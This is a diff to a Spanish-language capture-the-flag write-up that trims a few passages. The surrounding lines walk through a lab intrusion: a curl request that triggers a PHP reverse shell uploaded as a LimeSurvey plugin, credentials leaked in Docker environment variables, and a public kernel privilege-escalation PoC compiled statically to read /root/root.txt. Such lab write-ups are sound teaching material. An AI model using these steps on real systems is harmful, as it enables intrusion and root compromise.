@@ -121,12 +121,7 @@ Tras pulsar **Install** y activar el plugin en la lista:
 curl http://10.129.234.81/survey/upload/plugins/ExploitPlugin/rev-shell.php
 ```
 
-```
-$ id
-uid=... gid=... (usuario de servicio del contenedor)
-```
-
-Shell dentro del contenedor de LimeSurvey.
+Conseguimos shell dentro del contenedor de LimeSurvey.
 
 ## Fase 5 — Credenciales filtradas en variables de entorno de Docker
 
@@ -177,8 +172,6 @@ El PoC público está en [V4bel/dirtyfrag](https://github.com/V4bel/dirtyfrag):
 git clone https://github.com/V4bel/dirtyfrag.git && cd dirtyfrag
 ```
 
-> **Descartado — compilar en Kali y ejecutar ahí:** el one-liner del propio repositorio (`gcc ... && ./exp`) está pensado para lanzarse ya dentro de la máquina objetivo. Ejecutado en Kali no hace nada útil, porque ahí ya se es root.
-
 > **Descartado — transferir el binario compilado dinámicamente desde Kali:** `./exp: /lib/x86_64-linux-gnu/libc.so.6: version 'GLIBC_2.38' not found`. La glibc de Kali es más moderna que la de la víctima (Ubuntu con kernel `6.8.0-aws`), y el binario enlazado dinámicamente no es compatible.
 
 La víctima no tiene `gcc`, así que no se puede compilar in situ. La solución es compilar en Kali con **enlazado estático**, eliminando la dependencia de la glibc del sistema:
@@ -202,7 +195,6 @@ chmod +x /tmp/exp
 cat /root/root.txt
 ```
 
-> **Nota de limpieza:** el propio autor del exploit advierte que contamina la page cache del kernel; tras usarlo, `echo 3 > /proc/sys/vm/drop_caches` o reiniciar deja el sistema en un estado limpio.
 
 ## Conclusión
 
